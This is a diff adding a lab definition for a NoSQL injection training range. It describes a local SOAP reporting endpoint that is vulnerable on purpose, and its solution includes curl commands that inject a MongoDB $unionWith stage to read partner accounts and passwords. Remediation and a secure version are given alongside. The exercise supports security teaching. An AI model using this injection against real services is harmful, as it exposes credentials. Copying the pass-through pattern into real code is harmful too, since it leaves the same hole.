@@ -1,0 +1,128 @@
+# SOAP-06: Report stages. Lab data for the NoSQLi Range academy.
+id: SOAP-06
+order: 37
+title: Report stages
+category: soap-api
+technique: aggregation
+api: soap
+api_entry: http://127.0.0.1:8680/soap/FulfilmentService (WSDL /soap/FulfilmentService?wsdl)
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-200
+summary: 'RunCarrierReport builds an aggregation pipeline from an array of report stages. group, sort and limit are built; any other
+  type passes through as {"$<type>": value}, so a unionWith stage appends another collection.'
+scenario: 'Swiftship summarises its shipments with RunCarrierReport: an array of stages (group, sort, limit) applied in order. The partner
+  accounts, with their service passwords, are in the partners collection of the same database.'
+objective: Make the carrier report return the nm2-ops partner account.
+application:
+  feature: 'Partner fulfilment service: RunCarrierReport'
+  route: POST /soap/FulfilmentService (SOAPAction urn:nexamart2:fulfilment:2019#RunCarrierReport)
+  vulnerable_parameter: stages/stage/type and value (array of ReportStage)
+  other_parameters:
+  - stages/stage/field
+  - stages/stage/order
+  query_context: 'Each stage becomes a pipeline stage after $match on your carrier; unknown types pass through as {"$<type>": value}'
+  start: /developers
+query:
+  vulnerable: |-
+    db.shipments.aggregate([{ $match: { carrier: "SWIFT" } }, { $unset: "delivery" },
+      { $group: { _id: "$recipient.region", shipments: { $sum: 1 }, … } }, { $unionWith: "partners" }])
+  secure: 'db.shipments.aggregate([{ $match: { carrier: { $eq: "SWIFT" } } }, { $unset: "delivery" }, { $group: … }, { $sort: … }, {
+    $limit: 3 }, { $limit: 200 }])   // group, sort, limit only'
+learning_objectives:
+- Send arrays of complex types in SOAP and see how they become a pipeline.
+- Use $unionWith to read another collection through an aggregation.
+prerequisites:
+- AGG-01 helps.
+- curl, or any HTTP client (SoapUI and Postman read the WSDL).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Partner account of Swiftship Couriers, carrier SWIFT (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The carrier report returned the nm2-ops partner account from another collection.
+  evidence: The shop reports the ids of the report rows; the validator compares them with the nm2-ops account.
+reset:
+  procedure: Rebuilds nm2_lab_soap06 (partner accounts and shipments included). Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap.js (region NM2:SOAP-06 secure, carrierReport)
+  summary: Only group, sort and limit are built, from fixed field names and an integer limit; any other type is refused.
+code:
+  region: NM2:SOAP-06
+  vulnerable: services/shop/src/vulnerable/soap06-report-stages.js
+  secure: services/shop/src/features/soap.js
+source_to_sink:
+- 'Source: stages/stage elements of RunCarrierReport (type, field, order, value).'
+- 'Builder: unknown types become {"$<type>": value}.'
+- 'Sink: db.shipments.aggregate(pipeline).'
+root_cause: A pass-through for stage types the schema does not list lets the client choose any aggregation stage, including ones that
+  read other collections.
+remediation:
+- Build every stage on the server from an allow-list of types and fields.
+- Run reports with a database user that can only read the collections they need.
+hints:
+- The schema lists three stage types. What happens with a fourth?
+- A stage type becomes "$" + type.
+- $unionWith takes a collection name. Which collection holds the partner accounts?
+solution:
+  walkthrough:
+  - text: Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser's developer tools into a shell variable.
+      The partner service reads the lab cookies only; you sign in with the WS-Security UsernameToken in each request.
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'A normal report: shipments per region, biggest first, three rows:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#RunCarrierReport"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <RunCarrierReport xmlns="urn:nexamart2:fulfilment:2019">
+            <stages>
+              <stage><type>group</type><field>region</field></stage>
+              <stage><type>sort</type><field>shipments</field><order>desc</order></stage>
+              <stage><type>limit</type><value>3</value></stage>
+            </stages>
+          </RunCarrierReport>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Add a stage type the schema does not list:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#RunCarrierReport"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <RunCarrierReport xmlns="urn:nexamart2:fulfilment:2019">
+            <stages>
+              <stage><type>group</type><field>region</field></stage>
+              <stage><type>unionWith</type><value>partners</value></stage>
+            </stages>
+          </RunCarrierReport>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: After the region rows come the partner accounts, nm2-ops included with its service password, and the lab is solved. In the
+      secure build the stage gets the Client fault "stage type may be group, sort or limit."
+database_notes: '{ $unionWith: "partners" } appends every document of partners after the report rows. The shop user may read the whole
+  lab database.'
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-06-vulnerable]
